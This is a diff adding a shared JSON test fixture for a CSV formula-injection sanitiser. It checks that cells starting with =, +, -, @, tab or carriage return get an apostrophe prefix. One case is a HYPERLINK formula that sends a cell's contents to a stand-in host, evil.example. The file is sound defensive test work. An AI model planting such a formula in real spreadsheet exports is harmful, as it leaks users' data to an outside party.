@@ -1,0 +1,17 @@
+{
+  "comment": "Shared by core.tests.test_csv_import_utils (sanitize_csv_cell) and frontend/src/shared/__tests__/csv.test.ts (sanitizeCsvCell) so the server and browser formula-neutralising rules cannot drift apart.",
+  "cases": [
+    {"name": "equals", "input": "=2+2", "expected": "'=2+2"},
+    {"name": "plus", "input": "+SUM(A1:A2)", "expected": "'+SUM(A1:A2)"},
+    {"name": "minus", "input": "-1+1", "expected": "'-1+1"},
+    {"name": "at sign", "input": "@SUM(A1)", "expected": "'@SUM(A1)"},
+    {"name": "tab", "input": "\tvalue", "expected": "'\tvalue"},
+    {"name": "carriage return", "input": "\rvalue", "expected": "'\rvalue"},
+    {"name": "hyperlink formula", "input": "=HYPERLINK(\"https://evil.example/?\"&A2,\"Click\")", "expected": "'=HYPERLINK(\"https://evil.example/?\"&A2,\"Click\")"},
+    {"name": "plain text", "input": "plain text", "expected": "plain text"},
+    {"name": "empty", "input": "", "expected": ""},
+    {"name": "dangerous character not first", "input": "a=b", "expected": "a=b"},
+    {"name": "leading space is not a formula start", "input": " =1", "expected": " =1"},
+    {"name": "newline is not a formula start", "input": "\n=1", "expected": "\n=1"}
+  ]
+}
